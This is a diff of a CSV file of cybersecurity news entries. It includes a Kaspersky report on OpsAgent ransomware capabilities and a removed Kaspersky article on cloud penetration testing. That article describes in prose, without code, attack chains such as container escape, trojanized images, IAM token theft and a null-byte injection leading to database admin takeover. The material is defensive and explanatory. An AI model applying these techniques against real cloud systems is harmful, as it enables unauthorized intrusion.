 e3bcf888facd,e3bcf888facd,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",EY,Google News: EY,N/A,Article,How digital asset insurance can address theft and custody risks,https://news.google.com/rss/articles/CBMidkFVX3lxTFBodlc4bGlFQmlXc1p3TTctSFowMjlyM1BiRU5fVnlFcTU0MUFzSUtzek4zMGJYQkZSQ3JiYXE3WmpyZV9XZEZ6dUwzSmY3TE1pVDNrcTBWM010ZlNtOHBLUFRlYl9GU1M0bVJuUE5KeVZJcWJicHc?oc=5,,
 714f06e2952b,714f06e2952b,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Email and Collaboration Security; Identity Security Posture Management,Article,What Business Email Compromise (BEC) Looks Like & How to Catch It,https://www.huntress.com/blog/what-bec-looks-like,"6% of Identity Threat Detection and Response (ITDR) signals so far in 2026, according to the Huntress Tragic Quadrant, our ranking of the top attacker techniques by impact","If you're looking for a history lesson on your company's finances, start in your inbox, where you might find invoices and vendor details, along with the renewal haggling that shows exactly what you pay and to whom.
 
@@ -25499,6 +25611,8 @@ Managed Security Awareness Training (SAT) helps your people recognize when to pa
 Figure 3: Example of BEC activity flagged by ITDR
 
 The most dangerous BEC email looks exactly like the one you were expecting. Start defending your identities against BEC today with a free trial of Huntress Managed ITDR."
+27f69b9a516c,27f69b9a516c,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Clients’ Tax Data Accessed Amid Spate of Hacks,https://news.google.com/rss/articles/CBMirAFBVV95cUxQcVlMTU5aUmRTQ0NxcEVQaXdUUi01V1dNNHdxbmI2c1h0aW1yTFJHc3loSk9RbFE3Nl9JcGh2MVhOR2RTelF5djVLYUtUTmJOQTg4R19HUG9JWEFpekR4VV9sT3RFSU9LNlZnaXF4UTdkc2JBenZoejh3WVJTVXlVaV9hRWdDcWdxOVd6TkxyUmF2aS1zZTdBRVZvOFBqSjVhaVBKSFZaeVQycU12?oc=5,,
+68210927b49f,aa954e3f985a,2026-11-18 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada says client documents accessed in cybersecurity breach - National,https://news.google.com/rss/articles/CBMiZkFVX3lxTFBOWHhqQVdLOFVWMlg1eEJwOE5PVFd0SDFnQUQtX1drdm9scG9wZF9lQVRBcUdjRmNfbVlfT19CYUY3cVMwcXlmZlgtTzBuOGJHb09oOTViTkt6NllxWXFkaENCUFktUQ?oc=5,,
 a4f51c7b6f6a,a4f51c7b6f6a,2026-11-18 07:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Endpoint Security; Compliance Management; Threat Intelligence; Vulnerability Management,Article,The forced audit: how AuditTeam’s OpsAgent framework masks ransomware as consulting,https://securelist.com/auditteam-opsagent-forced-audit/122031/,"However, this does not mean the campaign is over, as the latest Rust implants found contained a configuration with the GitHub feature disabled","AuditTeam is an active threat group that uses the OpsAgent framework to compromise organizations across at least seven countries and territories. The campaign began in January 2026 and remained active through October 2026, at a minimum. In its ransom note, AuditTeam demands an “Audit & Consulting fee” in exchange for vulnerability reports. During this period, the group has infected dozens of organizations in Russia, Italy, the Philippines, Hong Kong, Senegal, Finland and China. The group’s leak site also claims victims in seven additional countries.
 
 OpsAgent provides file system management, process injection, privilege escalation, keylogging, screenshot capture, and network pivoting. During the campaign OpsAgent was transitioned from C++ to Rust while adding new capabilities including interactive shells and WebSocket upgrades. Its command-and-control domains use Amazon CloudFront subdomains, which OpsAgent discovers via a public GitHub repository. Two specialized modules extend its functionality. An antivirus/endpoint detection and response (AV/EDR) killer module installs a digitally signed Beijing Jiangmin Antivirus driver to terminate security products. A cryptor module encrypts files using AES-CBC or ChaCha20 with X25519 key exchange and targets database processes for termination prior to doing so.
@@ -33361,277 +33475,6 @@ Threat actor routes the captured session through a residential callback proxy (C
 References
 
 Riding the Rails: Threat Actors Abuse Railway.com PaaS as Microsoft 365 Token Attack Infrastructure: https://www.huntress.com/blog/railway-paas-m365-token-replay-campaign"
-6e8de2022b7f,6e8de2022b7f,2026-11-12 13:00 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Identity Security Posture Management; Cloud Risk Management,Article,Transcending the trust boundaries: how a cloud pentest works,https://securelist.com/how-a-cloud-pentest-works/121921/,"The assessment should answer five critical questions: Can an attacker read, modify, or delete other tenants’ data","Users trust a cloud provider to configure and maintain their IT services, including data storage. In turn, the provider guarantees that hosted services will stay up and that data will remain strictly confidential.
-
-To demonstrate that their platforms are secure, providers choose different strategies: some run bug bounty programs, some rely on regular internal audits, and some bring in external research teams. However, cloud pentest methodology still has plenty of blind spots: there’s no single standard, and the outcome depends on the experience and skill of the team.
-
-Most pentests in this area have historically focused on the external layer: the management console, customer interfaces, APIs, and the basic network perimeter. This layer is important, but it’s only the surface.
-
-In this introductory article, we share our approach to penetration testing of cloud environments, which we’ve developed over several years and dozens of projects. We don’t claim to cover every possible scenario. Instead, we want to show the reasoning behind our pentests and highlight less obvious points that are easy to miss.
-
-Key points
-
-Cloud infrastructure is more complex than a traditional web application. To simplify, you can think of it as a hotel with three zones: the booking website (External, the outermost layer), the guest rooms (Overlay, the logical layer), and the staff area (Underlay, the infrastructure or base layer). A cloud service is well protected if the trust boundaries between these zones cannot be breached.
-
-A cloud pentest’s value isn’t measured by the number of vulnerabilities found or by the mere fact that code ran. Remote command execution in an isolated tenant container is only the beginning of a pentest, not the end. The main goal is to assess whether an attacker can violate trust boundaries.
-
-The assessment should answer five critical questions: Can an attacker read, modify, or delete other tenants’ data? Can they take over the provider’s IAM service account? Does compromising a runtime environment lead to the attack spreading to other resources and services? Can the provider’s internal resources be affected from low-trust segments? Is a virtual environment escape possible?
-
-A negative result is still a result. If a pentester cannot move from the tenant plane to the provider overlay, that is a valuable finding. It shows which protection boundaries work in practice and which rely only on assumptions and need additional controls. However, it does not prove that the trust boundary is impossible to cross or that no other attack paths exist.
-
-Key terms
-
-Below, we explain some specific terms that are most often used in cloud infrastructures.
-
-Show definitions
-
-Tenant (think of a renter in an apartment building) is a logically isolated unit within a cloud platform. Examples include a user (such as an organization), a separate project or cloud account, or another unit of administrative and resource isolation.
-
-Tenant plane is the set of IT services and data that a tenant manages directly: virtual machines, Kubernetes clusters, databases, object storage, and managed applications.
-
-Management console is the graphical web interface and the entry point for the customer at the External layer.
-
-Service runtime is the actual environment in which a provider’s cloud product runs: a process, container, pod, virtual machine, or microVM.
-
-Service management plane consists of the provider’s internal components that create, update, restart, back up, and delete the service runtime.
-
-IAM service account (service identity) is a special digital identity for programs, bots, cloud services, or servers. It lets them access the required cloud resources automatically and securely, without human involvement.
-
-Context (in cloud security) is the set of attributes and credentials that define the current permissions and runtime environment of a subject in the system. It includes the identity in use (for example, a service account token, certificate, or key), the privilege level (roles and IAM policies), and the technical environment from which the request is initiated (container, virtual machine, or network segment).
-
-Initial zone is the context in which the researcher lands right after the first successful transition. It consists of the specific runtime, IAM service account (service identity), namespace, network routes, and the set of available services.
-
-Provider overlay is the provider’s internal environment, hidden from the customer, that is accessible from the initial zone: network segments, DNS zones, internal APIs, and management components.
-
-Control plane consists of the platform components that make global management decisions and change the platform state: they allocate resources, assign permissions, configure the network, and coordinate state.
-
-Data plane consists of the components that transfer or process user data and application traffic. Some components (or systems) sit at the intersection of different architectural layers, so they can’t automatically be assigned to the data plane or the control plane. Examples include logging, backup and billing systems. Their role changes depending on the task a component is performing at a given moment and how its work affects user traffic.
-
-Cell is a bounded portion of the platform in which compute, disk, network, or management components are shared (often tied to a region, availability zone, service type, or group of tenants).
-
-Pods are the smallest compute units in Kubernetes. A pod is one or more containers that are deployed on the same host and share common resources.
-
-Cross-tenant impact is confirmed impact from the context of one tenant on the resources of another, without a trust relationship defined by the architecture.
-
-Provider-level impact is impact on a provider’s management, infrastructure, or supply chain component that goes beyond the original tenant resource.
-
-Tenant workload is the set of compute resources, processes, and applications that a customer runs and uses in their tenant to perform business tasks. It includes virtual machines, containers (such as pods in Kubernetes), serverless functions, managed databases, and any other active services that process tenant data.
-
-What a pentester needs to check
-
-During a project, a pentester needs to examine not only the management console but also the boundaries that separate the tenant plane from managed services and the provider’s internal infrastructure. A single request passes through many components, from the API gateway to the storage system. A configuration error in any of them changes the attack context: the researcher takes over an IAM service account, gains access to the cloud’s internal network, or acquires the ability to affect another tenant.
-
-This is why a cloud pentest is not just a search for vulnerabilities in the management console, nor a sequential scan of cloud subnets. Above all, it means testing trust boundaries: verifying how transitions between zones with different trust levels are controlled. A more trusted zone must treat everything that comes from a less trusted zone as potentially hostile.
-
-What makes a boundary real? Controls such as authentication and authorization (IAM, RBAC), isolation (virtualization, containerization, network segmentation), cryptography (mTLS), input handling, and others. We build a map of potential boundaries and check each one: is it actually enforced by controls, or does it rely on assumptions (architectural, infrastructural, implementation-related, and others)?
-
-Cloud platform as a research target
-
-When we assess the security of a traditional system, we usually start from basic architectural patterns. For web applications, this is a typical stack of a web server (Nginx, Apache, and so on), server-side logic, object storage, and integrations with third-party services. For hardware solutions, it is a chain from physical interfaces to firmware and protocol handlers.
-
-Cloud platforms are different: how they’re actually built is highly uncertain. Cloud computing standards and reference architectures (such as NIST SP 800-145 and ISO/IEC 17788) define the roles of participants and the relationships between cloud components, but they don’t prescribe strict rules for how to build a platform.
-
-Because there is no single technical standard, a managed database that looks the same from the outside can run in an isolated virtual machine at one provider, in a namespace of a shared Kubernetes cluster at another, and in a dedicated tenant cluster at a third. The same variability applies to software choices. A provider can use OpenStack, Kubernetes, its own control plane, or a combination of them. This means a familiar product name doesn’t give a full picture of the system’s internal structure.
-
-That’s why a cloud pentest is harder than assessing a traditional system. Once the tenant trust boundary is breached (say, by escaping from a microVM to the host operating system), the job is no longer finding the next open port. It becomes reconstructing the architecture from indirect clues. The pentester puts the puzzle together by studying running processes, network routes, certificates, service names, and agent configurations. From these details, the researcher determines the role of each component and the trust boundaries between them.
-
-To keep our approach vendor-agnostic, we will look at cloud infrastructure without reference to specific brands. Depending on the architectural scenario, the same component can be implemented in fundamentally different ways. For example, in one case a managed database can run as a separate managed service isolated at the virtual machine level (where the main risks are hypervisor security and the management API). In another case, it can run as a container inside a shared Kubernetes cluster (where the threat comes from the possibility of container-to-host escape and the quality of namespace isolation).
-
-The hotel analogy and the three cloud layers
-
-There is no single standard for building cloud infrastructure. To make pentesting systematic, we use our own three-layer model of the cloud: External, Overlay, and Underlay. The easiest way to picture a cloud platform is as a large hotel. It has a public area for guests, back-of-house areas for staff, and technical floors with utility systems. This analogy doesn’t cover every detail, but it shows well how areas of responsibility are divided and how the transitions between them work.
-
-External layer: in a hotel, this is the booking website, the doors, and the front desk. At this layer, the pentester interacts with cloud components the way a typical user does: logs in to an account, calls the public API, creates IT services, and connects to their endpoints. Work at this layer is similar to external penetration testing or application security assessment. The main goal is to gain initial access from the outside to another customer’s tenant, or to move to the Overlay layer.
-
-The External layer is where tenant access is provided as intended. In a hotel, the tenant is the room itself: guests control the belongings and equipment in their own room, but their key card must not open neighboring rooms. In the cloud, customers manage only their own data, virtual machines, pods, databases, object storage (S3 buckets), and accounts within their own project. A tenant is not a separate infrastructure layer. It is what the user gets at the External layer. This is where the user’s legitimate privileges end and the first trust boundary, the one the pentester checks, begins.
-
-The provider’s service layer (Overlay): in a hotel, this is the “Staff only” area: kitchens, laundries, the control room, service corridors, and the master key system. In cloud infrastructure, this is the internal logical service management layer: runtime environments for managed services, schedulers, backup, monitoring (observability) and billing systems, the IAM system, and internal APIs. Customers use the results provided by these systems but must not get any access to them unwarranted by the architecture.
-
-Don’t confuse this term with an overlay network in traditional network engineering: a logical network on top of a transport underlay network, such as VXLAN segments. In our methodology, Overlay has a broader meaning: it’s the internal logical layer for running and managing cloud services, and it can be split differently depending on the cloud. For clarity, the table below divides it into two sublayers: runtime environments of tenant services and provider’s internal components.
-
-Infrastructure layer (Underlay): in a hotel, this is the utilities, electrical equipment, and physical access control systems that keep the building running. In the cloud, this is the hardware layer: physical servers, host operating systems, hypervisors, the transport network, storage systems, and out-of-band management. Careless testing at this layer can do serious damage.
-
-But the key point of this analogy is not the rooms themselves, but the doors between them. A vulnerability on a booking website is dangerous, but a master key left in a room that opens several or every door in the building is far more so. The same rule applies in the cloud: remote code execution (RCE) inside an isolated tenant container (pod) is only a local problem. Compromise of an IAM service account that manages the resources of a region affects the entire platform.
-
-The table below gives examples of components, pentester entry points, and assessment goals for each layer. We split the Overlay into two sublayers because the runtime environment of a tenant service and the provider’s internal infrastructure have different trust boundaries and different entry points.
-
-Layer
-
-What it contains
-
-Typical pentester entry point
-
-Main assessment goal
-
-External
-
-Public cloud interface (API), management console, IAM, endpoints for interacting with IT services, and SDK.
-
-The internet or a regular customer account.
-
-Gain initial access to the tenant, execute code, compromise an IAM service account (service identity).
-
-Overlay (IT services)
-
-Service runtime: the operating system and its components, provider and product agents, and database engine.
-
-User SQL queries, code executed inside jobs, imported plug-ins, or operating system images.
-
-Break out of the service runtime, find excessive privileges on the IAM service account (service identity) assigned to it.
-
-Overlay (provider components)
-
-Billing system, backups, monitoring, access control system, and internal cloud API.
-
-A confirmed initial zone obtained at the previous step or provided by the cloud provider to save time.
-
-Breach the boundaries between services, disrupt tenant isolation, find ways to interact with the control plane or IT services.
-
-Underlay
-
-Host operating systems, virtualization systems (hypervisors), the transport network, storage systems, baseboard management controllers (BMC), and other low-level mechanisms.
-
-A virtual machine the pentester controls, with access to the underlay, or a privileged IAM service account (service identity).
-
-Check the isolation of virtualization and neighboring workloads, as well as the real scale of the impact.
-
-A real cloud platform doesn’t always fit this matrix. A service can run in a separate virtual machine, in a pod in a shared cluster, or in a microVM. A hypervisor belongs to the Underlay, but its management API may be reachable from the Overlay. That’s why the layer a pentester is currently on (External, Overlay, or Underlay) depends not just on the IP address but on four attributes taken together:
-
-Who controls the cloud infrastructure component.
-
-Whose data and resources the component serves.
-
-Which IAM service account is used for interaction.
-
-How far its privileges extend.
-
-Where the trust boundaries lie
-
-When analyzing the network that supports a cloud’s internal infrastructure, it’s easy to wrongly assume there is only one trust boundary, between the tenant and the provider. But reaching the provider’s internal network may be only the first step. A real platform contains many zones with different trust levels, and compromising one component doesn’t necessarily give access to the whole infrastructure. For example, a user request may pass in sequence through the customer interface (the management console), then the tenant plane (a database), then the service runtime (the virtual machine that the database runs on), then the service management plane (an internal service that monitors database health), then the cloud control plane (an internal service that manages database resources). Only after that does it finally reach the infrastructure layer.
-
-Each transition changes the trust zone, but it doesn’t necessarily mean reaching a new subnet or obtaining root privileges. It’s like passing through turnstiles inside the same building. We haven’t left the building (a new subnet) or gotten keys to every door (root privileges), but at each checkpoint we have our badge checked again, because different security rules apply on the other side. Sometimes the boundary lies between two roles in the same process, sometimes between an API and a worker, and sometimes between a guest virtual machine and a hypervisor. At the boundary between an API and a worker, a vulnerability can arise from differences in data handling. For example, an internal cloud API accepts a string containing a null byte (\x00) from a user, considers it valid, and passes it on. A background worker then blindly trusts this data and inserts it into a low-level query to a PostgreSQL database. In C libraries, \x00 terminates a string. As a result, the database handler truncates the text at the point where this byte was injected. This breaks the logic of the SQL query or permission check and resets the regular user’s context. The system is then forced to change the password of the main administrator (postgres), which leads to full database takeover.
-
-Example 1. Strict isolation (managed database)
-
-A customer rents a managed database in their tenant. The tenant is allowed to run SQL queries but not allowed to connect to the operating system the database runs on. Here, the trust boundary lies between the permissions of a database role and the runtime environment of the database process. If, through the permitted SQL queries, the pentester manages to reach code execution at the operating system level as the service process, the pentester gains full access to the host’s resources. This lets them do more than just collect information. They can actively interact with the host: read and modify files, analyze running processes, establish network connections to internal services, and extract credentials (for example, an IAM service account token) to attack other cloud components.
-
-Example 2. Legitimate access (managed virtual machine)
-
-In another implementation, the provider supports SSH key authentication by design, and the user connects to the resource like to any other virtual machine. Formally, the product is still called a “managed database”, but the actual trust boundary shifts deeper, to the level where the guest OS interacts with the host infrastructure. In this case, SSH access to the operating system is not a violation in itself, because the service model allows it. What we need to test is the next boundary, the one between the service virtual machine and the management agents, metadata, host, or control plane.
-
-This leads to several practical rules:
-
-Normal execution of user code does not, by itself, prove an isolation breach. In IT services such as interactive notebooks, continuous integration (CI) runners, or serverless systems, code execution is a product feature.
-
-Gaining maximum privileges inside a pod does not mean gaining maximum privileges on the node. After crossing each trust boundary (for example, into a zone with different privileges or service accounts), you need to re-check what’s visible: processes, mount points, interfaces, devices, and IAM service accounts.
-
-An IAM service account token that a researcher finds is not necessarily useful. What matters is who issued it and which systems accept it. The tenant or service the token is bound to, and the actions it permits there, also matter.
-
-The fact that a tenant container can reach a provider’s internal IP address does not mean a compromise has occurred. In many clouds, some internal services are reachable over the network by design. For a real compromise, an attacker must either steal a service token or find an internal service that mistakenly accepts customer accounts or requires no authentication.
-
-Remote code execution inside the environment where a service runs does not mean access to the control plane. This is only the initial zone, from which the researcher must look for the next trust boundary: service tokens, the provider’s internal APIs, and neighboring containers.
-
-To tell a real trust boundary violation from a false positive, we use four sequential stages from the researcher’s perspective:
-
-Network visibility. The researcher can see the provider’s internal service from the tenant plane. This is not a breach yet, but it is the first sign that isolation may be insufficient.
-
-The researcher manages to authenticate to a service by presenting a token or certificate compromised at the previous step (for example, a service account token or a metadata token). This is serious, because the service treats the request as legitimate.
-
-The target object grants specific permissions to the current context. This is not yet the execution of dangerous operations, but only a check that they are allowed.
-
-Controlled action beyond the original trust boundary. The researcher performs the minimum safe action that confirms the previously obtained permissions work in practice. For example, they create a test record in a neighboring tenant (usually a second test tenant).
-
-The first two stages only produce a hypothesis that the trust boundary has been violated. The object is visible on the network and accepts requests, but that does not mean the researcher can change anything in it. Confirmed impact appears only in the last two stages, when the researcher obtains authorization and performs a controlled action beyond the original boundary. For example, network reachability of a neighboring database indicates insufficient network isolation, but cross-tenant impact appears only when the researcher can use the original context to perform an action on another tenant’s resource that the cloud model doesn’t allow, such as reading data. To keep the test ethical, the researcher demonstrates such reading only between their own test accounts, so real users’ data stays confidential.
-
-Attacker model and three research goals
-
-Dividing the cloud infrastructure into three layers (External, Overlay, and Underlay) helps define the attacker model for each layer. In penetration testing, the researcher can focus on one layer and look for every possible way to violate the nearest trust boundary. Another approach is to build a full attack chain across all layers. The attacker model also defines the starting point: the access level and position from which the pentest begins. Below is a general list of attacker models that apply to most cloud infrastructures:
-
-External attacker without an account. The test covers the public attack surface, registration, the login mechanism, externally accessible services, and the path to the first tenant context. Layer: External.
-
-Attacker with legitimate tenant access. This is the key model for a multi-tenant cloud: the tenant is entitled to create their own resources and tries to go beyond the limits those resources impose. Layer: External.
-
-Internal attacker with a compromised runtime. The starting point is a compromised process, pod, or virtual machine. This scenario is especially relevant for supply chain attacks. The researcher explores options for lateral movement in the network and host environment. Layer: Overlay or Underlay.
-
-Internal attacker with a compromised IAM service account token or an operator account. This model involves testing IAM and the cloud platform management processes. Layer: Overlay or Underlay.
-
-Regardless of the attacker model and the initial entry point, the research goals at the initial stage fall into three groups.
-
-1. Code execution first
-
-The goal of this approach is to execute arbitrary code inside a provider-managed environment. To do this, a pentester can attack a managed database, serverless function, CI/CD workload, PaaS application, tenant virtual machine, container, or virtual network gateway.
-
-Example of an attack chain through a managed service The pentester interacts with the managed service interface and finds a vulnerability in it (for example, CVE-2026-19478 in the case of the GitLab web interface) or in add-on modules deployed by the cloud provider. The vulnerability allows the researcher to execute code remotely inside the runtime (operating system), find an IAM service account, and use it to gain access to the resource management service. The researcher can then look for vulnerabilities in that service and penetrate the provider overlay.
-
-Example of an attack chain through a virtual environment The chain begins with the compromise of a tenant workload. The researcher plants malicious code in a popular OS or container image in advance. A cloud tenant downloads and runs the trojanized image, and the attacker gains access inside that specific container. Next, the attacker finds ways to escape the container (using CVE-2026-43284) into the runtime: the container runtime, hypervisor, or host agent. From there, they reach the host shared with other containers and can affect the provider’s management components.
-
-2. Credentials first
-
-Rather than gaining access to a runtime environment, the researcher may obtain credentials that cloud services accept as valid: a service account token, metadata access credentials, an mTLS certificate, a bootstrap token, or an object storage key.
-
-In this scenario, the move into the provider overlay doesn’t come from breaking network isolation. It happens through legitimate platform functionality. The network may be well segmented, but an over-privileged IAM service account token that the attacker manages to extract (for example, from environment variables or metadata) can legitimately call an internal API through a standard gateway or token exchange service.
-
-3. Administrative or service context
-
-The goal of this scenario is to bypass technical restrictions by gaining legitimate access through channels intended for staff. The route often starts with targeting people (phishing, insiders, or leaked employee or contractor credentials). However, the final entry point into the internal environment is technical: a connection through the operator’s VPN, a support portal, a remote support tool, an administrative workstation, an SSH certificate, or a serial console. Although the route often starts with compromising a person, the resulting initial zone (the technical context with certain privileges and access to resources where the researcher ends up) can match the first scenario. For example, access to a managed database host (DBaaS host) can be obtained not by exploiting a vulnerability but through a legitimate administrative channel, which is then used for privilege escalation.
-
-Sorting out the architectural zoo
-
-After moving deeper into the cloud infrastructure and gaining access to a node, the pentester analyzes local artifacts. Completely different architectures can hide behind the same managed service.
-
-OpenStack-like infrastructure
-
-IaaS services based on OpenStack usually include a large set of components: an IAM service account, compute resources, networking, images and block storage, as well as API processes, workers, a message broker, and platform state databases. A managed service built on top of such an IaaS layer can use a separate virtual machine for each database instance, several instances on a shared virtual machine, a Kubernetes cluster on virtual workers, or even a dedicated tenant for a specific product.
-
-A message broker such as RabbitMQ is typical for OpenStack, but finding one doesn’t prove that the target is a stock OpenStack deployment. The provider may have changed the trust model, added its own API, and replaced some of the components.
-
-Kubernetes-based platforms
-
-In clouds of this type, a central Kubernetes cluster controls the entire infrastructure: not only containers but also virtual machines, other tenant Kubernetes clusters, and managed services. At the service runtime level, a product can run as a pod in a shared namespace, an application inside a tenant, a KubeVirt virtual machine, or a worker node of a separate cluster. From the outside, they all look like the same product, but their trust boundaries and the attack surface behind them differ radically.
-
-Because the platform is managed through a Kubernetes cluster, where the service account token is the main unit of authorization, it’s especially important to determine where the IAM service account you obtained during the pentest lives: in a tenant cluster, in a managed cluster, or with an operator that serves multiple tenants. Identical-looking tokens may have permissions for only one pod, or they may allow changing resources in several environments at once.
-
-Custom control plane and configuration management systems
-
-A provider may forgo off-the-shelf platforms altogether. For example, in this kind of architecture, a provider might build its public API in-house, deploy virtual machines through libvirt or a lightweight IaaS layer, automate networking with scripts around Open vSwitch (OVS), build object storage on Ceph, and distribute node configuration through SaltStack or another configuration management system.
-
-In this architecture, a virtual machine management service might get its settings from an internal HTTP service, a script with shared credentials might run backups, billing might receive events from a queue, and an internal agent might talk to the control plane over mTLS. Almost every component here is specific to the provider. The main risk area is not vulnerabilities in well-known products, such as those built on open-source solutions, but logic errors at the junctions between internal systems.
-
-Mixed-stack platform
-
-In practice, the most common setup is a mix of approaches
-
-The infrastructure core (IaaS layer) is built on OpenStack
-
-Kubernetes runs the managed services
-
-The storage system runs on Ceph
-
-IAM, billing systems, and the internal API are custom-built.
-
-Here are some clues that can help form initial hypotheses about the environment:
-
-A Kubernetes token and cluster DNS in the runtime environment of the host under investigation suggest that the service is running in the context of a pod.
-
-A running qemu-guest-agent process indicates that we are inside a virtual machine rather than on a physical server.
-
-Attached Ceph/RBD volumes point to a separate storage plane in the platform architecture, implemented as distributed block storage.
-
-A large number of CNI or Open vSwitch (OVS) network interfaces means that this is a shared Kubernetes node
-
-However, any such clue needs additional verification tests.
-
-Example of a mixed-stack cloud platform
-
-How to choose the next trust boundary
-
-After the pentester has examined the initial zone, the next route depends on a combination of two factors:
-
-Network visibility: which segments, services, and tenants are reachable.
-
-Available trust level: which credentials, certificates, and API methods are accepted as valid in those segments.
-
-Sometimes the network has almost no restrictions, but all services require correct mTLS authentication. In other cases, the network is almost completely closed, but a discovered service account can create resources across the entire region through the standard API. For this reason, network reachability (open ports) and the IAM service account must be [truncated for CSV - full text is in the JSON export]"
 353dd0868473,353dd0868473,2026-11-12 11:00 UTC,"Attacks, Breaches & Threat Intel",,Sonatype Blog,Code Security,Article,Managing Software Supply Chains with Nexus Repository Insights,https://www.sonatype.com/blog/beyond-storage-your-repository-as-software-inventory,"But when more tools and teams contribute to a build, making software available is only part of the job","Repositories give teams a managed source for build inputs. They proxy public registries, host internal components, and cache packages.
 
 That work remains essential. But when more tools and teams contribute to a build, making software available is only part of the job.
@@ -34646,10 +34489,10 @@ Citing publicly available information on the attacks, he noted that several were
 Maersk hasn’t experienced a serious cyber incident since the NotPetya campaign in 2017, which it claimed at the time may have cost the firm as much as $300m.
 
 Image credit: Mariusz Bugno / Shutterstock.com"
+b84d66e459c0,f4f3c6b93ae5,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",WWT,Google News: WWT,N/A,Article,Illumio Puts Breach Containment at the Centre of AI Resilience with WWT’s ARMOR,https://news.google.com/rss/articles/CBMixAFBVV95cUxNOEx4WllaQmtXb1RvcnRrS0lwVWNGbUQ3TXNLaXh3NkhhWXdEMjIzLVVZQVVac2ZIMDNYelQxOGNVUzFsM3VBbTByQXQtQ0NQelZPVlI1RGRfQ0RfYTBhOTFfVExoYW1IcTRrWVN2YTRzLTUzX2tMRF9nRVFQSXowSnV3UTNnOEh1M3d0cTFNd2FpYkJENGZRcXRGalpxeG9Ud0g4cktVSWlmUWp4a3ZjdmduTUo2NXpHbkFXOEtqYVBnN3JI?oc=5,,
 e1111e87cbfe,13d7df44cf0d,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",NCC Group,Google News: NCC Group,Endpoint Security; Threat Intelligence,Article,Qilin Ransomware Gang Leader Allegedly Identified as 36-Year-Old Russian Man,https://news.google.com/rss/articles/CBMiYEFVX3lxTE0tU3VBWmlpMktsRVRjMkNRSm8tOE1LX2h6bTJ1dElvUWwyUG5RaHFMWlRXOTh5eTZSRk9udk1SQjFVek4yZlIzbng0THF3NnQwTFU3T1BVTXplQkRIT0xELdIBZkFVX3lxTE5BM1lHdmpSTHdSaUVtcC1sYk9wQ0JNa1RaSGZKOUdURzQ2QUxZbTdHSGlhNWxIeVZxems3TFl3b05XX1dqbGsyS2xReWpHMFN6dHBtX1c5YjRkcnlVVjNZNlRrNXJldw?oc=5,,
 769b8635a5da,769b8635a5da,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",SonicWall,Google News: SonicWall,N/A,Article,SonicWall data shows hackers probing UK retailers’ online storefronts,https://news.google.com/rss/articles/CBMieEFVX3lxTFBMV01MVUZxTUdlWGUzZW9JcEFaMFNkc1BEa0JhakRJTHJYcGF4UDZraDJNVDBILUNDSWpieWxFQVVYV0Zpejl4a0FhVE1uVW9jY1dRaVFoSGZza1UwS3ZHRkxUNlVod2lnWUVGM29pVEprNlNnQlBaUA?oc=5,,
 71b924c3ec95,71b924c3ec95,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",SonicWall,Google News: SonicWall,Data Security Posture Management,Article,"Hackers are preparing for Black Friday too - but they want customer data, not bargains",https://news.google.com/rss/articles/CBMihwFBVV95cUxQZkxYVS14dDFhQUlrZ005SVRUbGhyZ09tRXlTOFhQQnU5TGFrTFR1YnFyTUlPWmhzTXN1Q0UyX0lzc0RkQzI5QmhZOFNFTG1XeVBSNndQbi1KN1VmcFFFRThqLTM1YW9KS3E0R3FzUkI2bU91OWVLaE5TWGd2cTRqMEZyMmFsRlU?oc=5,,
-b84d66e459c0,f4f3c6b93ae5,2026-11-12 08:00 UTC,"Attacks, Breaches & Threat Intel",WWT,Google News: WWT,N/A,Article,Illumio Puts Breach Containment at the Centre of AI Resilience with WWT’s ARMOR,https://news.google.com/rss/articles/CBMixAFBVV95cUxNOEx4WllaQmtXb1RvcnRrS0lwVWNGbUQ3TXNLaXh3NkhhWXdEMjIzLVVZQVVac2ZIMDNYelQxOGNVUzFsM3VBbTByQXQtQ0NQelZPVlI1RGRfQ0RfYTBhOTFfVExoYW1IcTRrWVN2YTRzLTUzX2tMRF9nRVFQSXowSnV3UTNnOEh1M3d0cTFNd2FpYkJENGZRcXRGalpxeG9Ud0g4cktVSWlmUWp4a3ZjdmduTUo2NXpHbkFXOEtqYVBnN3JI?oc=5,,
 ee95a30174d1,ee95a30174d1,2026-11-12 00:00 UTC,"Attacks, Breaches & Threat Intel",,Cofense Blog,AI Security; Email and Collaboration Security,Article,Cofense Advances AI-Driven Phishing Defense with Adaptive Classification and Automation,https://cofense.com/blog/cofense-advances-ai-driven-phishing-defense-with-adaptive-classification-and-automation,"Unlike static AI models, Cofense’s enhanced AI combines the power of its globally trained phishing detection models with AI trained on an organization’s own analyst decisions...","Enhanced AI Classification Engine in Cofense Triage learns from analyst decisions and enables automated processing of high-confidence email classifications
 
 LEESBURG, Va., November 12, 2026 – Cofense, the leader in AI-driven post-perimeter phishing defense, today announced enhancements to its Phishing Defense Platform with an updated AI Classification Engine (AICE) within its Phishing Remediation solution. AICE uses customer-trained AI to classify reported emails based on an organization's unique categories and enables automated processing of high-confidence decisions. This helps security teams reduce manual triage, accelerate phishing response, and free analysts to focus on complex threats that require human expertise.
@@ -36247,7 +36090,6 @@ Jason Christopher, SANS Principal Instructor and author of the report, argued th
 “Industrial security has come a long way over the past decade, and the data this year shows how much is still left to do,” he added.
 
 “What happens after the alarm comes down to rehearsal: who runs the plant by hand, who holds the knowledge that is not written down, and what the fallback is if a vendor is unavailable. Most of the industry has not answered those questions yet.”"
